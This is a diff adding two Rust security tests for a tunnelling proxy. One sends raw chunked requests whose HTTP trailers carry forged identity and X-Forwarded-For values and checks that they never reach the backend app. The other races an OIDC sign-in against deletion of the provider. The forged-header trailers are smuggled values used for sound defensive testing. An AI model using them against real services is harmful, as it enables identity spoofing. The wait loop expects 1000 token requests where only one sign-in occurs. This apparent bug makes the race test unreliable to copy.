+async fn a_request_trailer_never_names_who_is_asking() {
+    let env = server().await;
+    let cast = Cast::new(&env).await;
+    let app = EvilApp::start(labelled("wiki")).await;
+    let site = hostname(cast.add(&env, &cast.laptop_a, &[&app.port.to_string(), "--name", "site", "--public"]).await["public_url"].as_str().unwrap());
+    let wiki = hostname(cast.add(&env, &cast.laptop_a, &[&app.port.to_string(), "--name", "wiki", "--tag", TEAM_A]).await["public_url"].as_str().unwrap());
+    let carol = tunnel_cookie(&env, &wiki, &cast.carol.cookie).await.unwrap();
+    let forged = [
+        ("X-MagicPipes-User", "root@example.com"),
+        ("X-MagicPipes-User-Id", "us_root"),
+        ("X_MagicPipes_User", "root@example.com"),
+        ("X-Forwarded-For", "203.0.113.66"),
+        ("X_Forwarded_For", "203.0.113.66"),
+    ];
+    let trailer: String = forged.iter().map(|(k, v)| format!("{k}: {v}\r\n")).chain(["X-Theirs: 1\r\n".to_string()]).collect();
+    let p = env.https_port;
+    for (host, cookie) in [(&site, String::new()), (&wiki, carol)] {
+        for te in ["", "TE: trailers\r\n"] {
+            let cookie_line = if cookie.is_empty() { String::new() } else { format!("Cookie: {cookie}\r\n") };
+            let req = format!(
+                "POST /post HTTP/1.1\r\nHost: {host}:{p}\r\n{cookie_line}{te}Trailer: X-MagicPipes-User, X-Forwarded-For, X-Theirs\r\nTransfer-Encoding: chunked\r\nConnection: close\r\n\r\n5\r\nhello\r\n0\r\n{trailer}\r\n"
+            );
+            let text = raw(&env, host, p, req.as_bytes()).await;
+            assert_eq!(statuses(&text).first(), Some(&200), "{host}: {text}");
+        }
+    }
+    let seen: Vec<Seen> = app.seen().into_iter().filter(|s| s.path == "/post").collect();
+    assert_eq!(seen.len(), 4, "{:?}", app.paths());
+    let mut wrong = Vec::new();
+    for s in &seen {
+        assert_eq!(s.body, b"hello", "the control: the body arrives");
+        let host = s.all("host").first().copied().unwrap_or_default().to_string();
+        for (k, v) in forged {
+            if s.trailers.iter().any(|(n, x)| n.eq_ignore_ascii_case(k) && x == v) {
+                wrong.push(format!("{host}: the trailer {k}: {v} reached the app"));
+            }
+            if s.all(k).contains(&v) {
+                wrong.push(format!("{host}: {k}: {v} reached the app as a header"));
+            }
+        }
+    }
+    let trailers_arrive = seen.iter().any(|s| !s.trailers.is_empty());
+    eprintln!("trailers reach the application at all: {trailers_arrive}");
+    assert!(wrong.is_empty(), "{} (trailers arrive at all: {trailers_arrive})", wrong.join("\n"));
+}
+
+/// LR-25, SEC-030, ISO-I6. A sign-in through a provider that is in flight when an administrator
+/// removes the provider (the server is waiting on the provider's token endpoint) gives nothing
+/// once it finishes: no session, and the provider's tag rule gives no tag. The controls: the
+/// removal is logged, and the provider's sign-in and rule worked before.
+#[tokio::test(flavor = "multi_thread", worker_threads = 4)]
+#[ignore = "SEC candidate T05-7: a sign-in in flight when its provider is removed still makes a session and a rule's tag"]
+async fn a_sign_in_in_flight_when_its_provider_goes_gives_nothing() {
+    use std::sync::atomic::Ordering::SeqCst;
+    let env = server().await;
+    let cast = Cast::new(&env).await;
+    let idp = common::FakeOidc::start().await;
+    let app = CountingApp::start("bob-ci").await;
+    let ci = hostname(cast.add(&env, &cast.laptop_b, &[&app.port.to_string(), "--name", "ci", "--tag", TEAM_B]).await["public_url"].as_str().unwrap());
+    add_provider(&env, &cast.root.cookie, &idp, "idp", &["link_by_email"]).await;
+    let (s, v) = env.api_json("POST", "/api/v1/tag-rules", Some(&cast.admin), json!({ "source": idp.issuer, "claim": "groups", "value": "eng", "tag": TEAM_B })).await;
+    assert_eq!(s, StatusCode::CREATED, "{v}");
+    let mut mallory = common::OidcPerson::new("mallory-sub", &cast.mallory.email);
+    mallory.claims = json!({ "groups": ["eng"] });
+    *idp.person.lock().unwrap() = mallory.clone();
+    let first = oidc_sign_in(&env, "idp").await;
+    assert!(first.cookie.is_some(), "the control: the provider signs her in: {}", first.html);
+    let hold = std::sync::Arc::new(tokio::sync::Semaphore::new(0));
+    mallory.hold_token = Some(hold.clone());
+    *idp.person.lock().unwrap() = mallory;
+    let remove = async {
+        let until = std::time::Instant::now() + Duration::from_secs(30);
+        while idp.token_requests.load(SeqCst) < 1000 {
+            assert!(std::time::Instant::now() < until, "the sign-in never reached the token endpoint");
+            tokio::time::sleep(Duration::from_millis(20)).await;
+        }
+        let page = env.ui("/settings/providers/idp", Some(&cast.root.cookie), None).await;
+        let gone = env.ui("/settings/providers/idp/delete", Some(&cast.root.cookie), Some(&[("csrf", &page.csrf())])).await;
+        assert!(gone.status.is_redirection(), "{} {}", gone.status, gone.html);
+        hold.add_permits(1);
+    };
+    let (late, ()) = tokio::join!(oidc_sign_in(&env, "idp"), remove);
+    assert!(audit(&env, &cast.admin).await.iter().any(|e| e["action"] == "settings.oidc.delete"), "the control: the provider is gone");
+    let mut wrong = Vec::new();
+    if let Some(c) = &late.cookie
+        && env.ui("/account", Some(c), None).await.status == StatusCode::OK
+    {
+        wrong.push("the sign-in that finished after the removal made a working session".to_string());
+    }
+    if tunnel_cookie(&env, &ci, &cast.mallory.cookie).await.is_ok() {
+        wrong.push("the removed provider's rule gave her team:b, which opens ci".to_string());
+    }
+    assert!(wrong.is_empty(), "{}", wrong.join("\n"));
+}
